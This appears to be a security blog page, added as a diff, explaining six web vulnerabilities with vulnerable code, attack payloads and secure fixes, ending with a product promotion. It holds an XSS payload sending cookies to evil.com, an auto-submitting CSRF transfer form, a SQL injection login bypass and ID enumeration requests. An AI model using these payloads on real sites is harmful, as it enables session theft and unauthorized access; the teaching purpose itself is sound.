@@ -1,0 +1,363 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Critical Web Vulnerabilities: Real-World Examples & Prevention</title>
+    <meta name="description" content="Learn about the most critical web vulnerabilities with real-world examples, exploitation techniques, and prevention strategies. Essential guide for developers and security professionals.">
+    <meta name="keywords" content="web vulnerabilities, SQL injection, XSS, CSRF, security, OWASP, prevention, exploitation">
+    
+    <!-- Open Graph / Facebook -->
+    <meta property="og:type" content="article">
+    <meta property="og:title" content="Critical Web Vulnerabilities: Real-World Examples & Prevention">
+    <meta property="og:description" content="Learn about the most critical web vulnerabilities with real-world examples, exploitation techniques, and prevention strategies.">
+    <meta property="og:image" content="https://pantaclementino.github.io/web-security-blog/og-image.png">
+    
+    <!-- Twitter -->
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:title" content="Critical Web Vulnerabilities: Real-World Examples & Prevention">
+    <meta property="twitter:description" content="Learn about the most critical web vulnerabilities with real-world examples, exploitation techniques, and prevention strategies.">
+    
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            line-height: 1.6;
+            color: #333;
+            background: #f5f5f5;
+        }
+        .container { max-width: 900px; margin: 0 auto; padding: 20px; }
+        header {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            padding: 60px 20px;
+            text-align: center;
+        }
+        header h1 { font-size: 2.5em; margin-bottom: 10px; }
+        header p { font-size: 1.2em; opacity: 0.9; }
+        article {
+            background: white;
+            padding: 40px;
+            margin: 20px 0;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+        }
+        article h2 { color: #667eea; margin: 30px 0 15px 0; }
+        article h3 { color: #333; margin: 25px 0 12px 0; }
+        article p { margin-bottom: 15px; }
+        article ul, article ol { margin: 15px 0; padding-left: 30px; }
+        article li { margin-bottom: 8px; }
+        .code-block {
+            background: #2d2d2d;
+            color: #f8f8f2;
+            padding: 20px;
+            border-radius: 6px;
+            overflow-x: auto;
+            margin: 20px 0;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+        }
+        .vulnerability-box {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        .prevention-box {
+            background: #d4edda;
+            border-left: 4px solid #28a745;
+            padding: 20px;
+            margin: 20px 0;
+            border-radius: 4px;
+        }
+        .cta-banner {
+            background: #ff6b6b;
+            color: white;
+            padding: 20px;
+            text-align: center;
+            margin: 20px 0;
+            border-radius: 8px;
+        }
+        .cta-banner a {
+            color: white;
+            font-weight: bold;
+            text-decoration: underline;
+        }
+        .nav-links {
+            background: white;
+            padding: 15px;
+            margin: 20px 0;
+            border-radius: 8px;
+            text-align: center;
+        }
+        .nav-links a {
+            color: #667eea;
+            text-decoration: none;
+            margin: 0 15px;
+            font-weight: 500;
+        }
+        .nav-links a:hover { text-decoration: underline; }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>Critical Web Vulnerabilities</h1>
+        <p>Real-World Examples & Prevention Strategies</p>
+    </header>
+
+    <div class="container">
+        <div class="nav-links">
+            <a href="index.html">Home</a>
+            <a href="article2.html">Security Testing Guide</a>
+            <a href="article3.html">Developer Mistakes</a>
+            <a href="article4.html">Advanced Testing</a>
+            <a href="products.html">Products</a>
+        </div>
+
+        <article>
+            <h2>Introduction</h2>
+            <p>Web vulnerabilities continue to pose significant risks to organizations of all sizes. This comprehensive guide explores the most critical vulnerabilities with real-world examples, exploitation techniques, and proven prevention strategies.</p>
+
+            <h2>1. SQL Injection (SQLi)</h2>
+            <p>SQL Injection remains one of the most dangerous web vulnerabilities, allowing attackers to manipulate database queries and access sensitive data.</p>
+
+            <h3>Real-World Example</h3>
+            <div class="vulnerability-box">
+                <strong>Vulnerable Code:</strong>
+                <div class="code-block">
+// Node.js with Express
+app.post('/login', (req, res) => {
+  const query = `SELECT * FROM users WHERE username='${req.body.username}' AND password='${req.body.password}'`;
+  db.query(query, (err, results) => {
+    // ...
+  });
+});
+                </div>
+                <strong>Attack Payload:</strong>
+                <div class="code-block">
+username: admin' --
+password: anything
+                </div>
+            </div>
+
+            <div class="prevention-box">
+                <strong>Secure Implementation:</strong>
+                <div class="code-block">
+// Using parameterized queries
+app.post('/login', (req, res) => {
+  const query = 'SELECT * FROM users WHERE username = ? AND password = ?';
+  db.query(query, [req.body.username, req.body.password], (err, results) => {
+    // ...
+  });
+});
+                </div>
+            </div>
+
+            <h2>2. Cross-Site Scripting (XSS)</h2>
+            <p>XSS attacks inject malicious scripts into web pages viewed by other users, enabling session hijacking, data theft, and malware distribution.</p>
+
+            <h3>Types of XSS</h3>
+            <ul>
+                <li><strong>Reflected XSS:</strong> Malicious script comes from the current HTTP request</li>
+                <li><strong>Stored XSS:</strong> Malicious script is stored in the application's database</li>
+                <li><strong>DOM-based XSS:</strong> Vulnerability exists in client-side code rather than server-side</li>
+            </ul>
+
+            <h3>Real-World Example</h3>
+            <div class="vulnerability-box">
+                <strong>Vulnerable Code:</strong>
+                <div class="code-block">
+// PHP
+$search = $_GET['q'];
+echo "&lt;h2&gt;Search results for: " . $search . "&lt;/h2&gt;";
+                </div>
+                <strong>Attack Payload:</strong>
+                <div class="code-block">
+?q=&lt;script&gt;document.location='http://evil.com/steal?cookie='+document.cookie&lt;/script&gt;
+                </div>
+            </div>
+
+            <div class="prevention-box">
+                <strong>Secure Implementation:</strong>
+                <div class="code-block">
+// PHP with proper escaping
+$search = htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8');
+echo "&lt;h2&gt;Search results for: " . $search . "&lt;/h2&gt;";
+
+// Or use a templating engine with auto-escaping
+// Twig: {{ search|e }}
+                </div>
+            </div>
+
+            <h2>3. Cross-Site Request Forgery (CSRF)</h2>
+            <p>CSRF attacks force authenticated users to execute unwanted actions on a web application where they're currently authenticated.</p>
+
+            <h3>Real-World Example</h3>
+            <div class="vulnerability-box">
+                <strong>Vulnerable Code:</strong>
+                <div class="code-block">
+// Node.js - No CSRF protection
+app.post('/transfer', (req, res) => {
+  const amount = req.body.amount;
+  const recipient = req.body.recipient;
+  // Transfer money without verifying request origin
+  transferMoney(req.user.id, recipient, amount);
+});
+                </div>
+                <strong>Attack Scenario:</strong>
+                <div class="code-block">
+&lt;!-- Malicious website --&gt;
+&lt;form action="https://bank.com/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="amount" value="10000"&gt;
+  &lt;input type="hidden" name="recipient" value="attacker_account"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;
+                </div>
+            </div>
+
+            <div class="prevention-box">
+                <strong>Secure Implementation:</strong>
+                <div class="code-block">
+// Generate CSRF token
+const csrfToken = crypto.randomBytes(32).toString('hex');
+req.session.csrfToken = csrfToken;
+
+// Include token in forms
+&lt;form method="POST"&gt;
+  &lt;input type="hidden" name="_csrf" value="{{csrfToken}}"&gt;
+  &lt;!-- other fields --&gt;
+&lt;/form&gt;
+
+// Verify token on POST requests
+app.post('/transfer', (req, res) => {
+  if (req.body._csrf !== req.session.csrfToken) {
+    return res.status(403).send('Invalid CSRF token');
+  }
+  // Process transfer
+});
+                </div>
+            </div>
+
+            <h2>4. Insecure Direct Object References (IDOR)</h2>
+            <p>IDOR vulnerabilities occur when an application provides direct access to objects based on user-supplied input, allowing attackers to access unauthorized data.</p>
+
+            <h3>Real-World Example</h3>
+            <div class="vulnerability-box">
+                <strong>Vulnerable Code:</strong>
+                <div class="code-block">
+// API endpoint without authorization check
+app.get('/api/invoices/:id', (req, res) => {
+  const invoiceId = req.params.id;
+  const invoice = db.getInvoice(invoiceId);
+  res.json(invoice);
+});
+                </div>
+                <strong>Attack:</strong>
+                <div class="code-block">
+GET /api/invoices/1234  // User's invoice
+GET /api/invoices/1235  // Another user's invoice (unauthorized)
+GET /api/invoices/1236  // Yet another user's invoice
+                </div>
+            </div>
+
+            <div class="prevention-box">
+                <strong>Secure Implementation:</strong>
+                <div class="code-block">
+// Check ownership before returning data
+app.get('/api/invoices/:id', (req, res) => {
+  const invoiceId = req.params.id;
+  const invoice = db.getInvoice(invoiceId);
+  
+  // Verify the invoice belongs to the authenticated user
+  if (invoice.userId !== req.user.id) {
+    return res.status(403).send('Access denied');
+  }
+  
+  res.json(invoice);
+});
+                </div>
+            </div>
+
+            <h2>5. Security Misconfigurations</h2>
+            <p>Security misconfigurations are the most common vulnerability, often resulting from incomplete or ad hoc configurations, open cloud storage, misconfigured HTTP headers, and verbose error messages.</p>
+
+            <h3>Common Misconfigurations</h3>
+            <ul>
+                <li>Default credentials unchanged</li>
+                <li>Unnecessary features enabled</li>
+                <li>Default accounts still active</li>
+                <li>Directory listing enabled</li>
+                <li>Verbose error messages exposed</li>
+                <li>Security headers missing</li>
+            </ul>
+
+            <div class="vulnerability-box">
+                <strong>Example: Exposed Admin Panel</strong>
+                <div class="code-block">
+# Default credentials
+Username: admin
+Password: admin123
+
+# Accessible without authentication
+https://example.com/admin/
+https://example.com/phpmyadmin/
+                </div>
+            </div>
+
+            <div class="prevention-box">
+                <strong>Prevention Checklist:</strong>
+                <ul>
+                    <li>Change all default credentials</li>
+                    <li>Disable unnecessary features and accounts</li>
+                    <li>Implement proper access controls</li>
+                    <li>Configure security headers (CSP, X-Frame-Options, etc.)</li>
+                    <li>Use custom error pages</li>
+                    <li>Regular security audits and penetration testing</li>
+                </ul>
+            </div>
+
+            <h2>6. Broken Authentication</h2>
+            <p>Broken authentication occurs when authentication mechanisms are implemented incorrectly, allowing attackers to compromise passwords, keys, or session tokens.</p>
+
+            <h3>Common Issues</h3>
+            <ul>
+                <li>Permitting weak passwords</li>
+                <li>Session IDs exposed in URLs</li>
+                <li>Session IDs not rotated after login</li>
+                <li>Not invalidating session IDs on logout</li>
+                <li>Storing passwords in plain text</li>
+            </ul>
+
+            <div class="prevention-box">
+                <strong>Best Practices:</strong>
+                <ul>
+                    <li>Implement multi-factor authentication (MFA)</li>
+                    <li>Use strong password policies</li>
+                    <li>Hash passwords with bcrypt, scrypt, or Argon2</li>
+                    <li>Implement proper session management</li>
+                    <li>Use secure, HTTP-only cookies for session IDs</li>
+                    <li>Implement account lockout after failed attempts</li>
+                </ul>
+            </div>
+
+            <h2>Conclusion</h2>
+            <p>Understanding these critical vulnerabilities is essential for building secure web applications. By implementing the prevention strategies outlined in this guide, you can significantly reduce the risk of security breaches.</p>
+            
+            <p>Remember: security is an ongoing process, not a one-time task. Regular security audits, penetration testing, and staying updated with the latest threats are crucial for maintaining a strong security posture.</p>
+
+            <div class="cta-banner">
+                <h3>🔒 Want to Master Web Security?</h3>
+                <p>Get our comprehensive security toolkit with 200+ checklist items, report templates, and advanced guides.</p>
+                <p><a href="products.html">View Products →</a></p>
+            </div>
+        </article>
+
+        <div class="nav-links">
+            <a href="index.html">← Back to Home</a>
+            <a href="products.html">View Products</a>
+            <a href="free-checklist.html">Get Free Checklist</a>
+        </div>
+    </div>
+</body>
+</html>
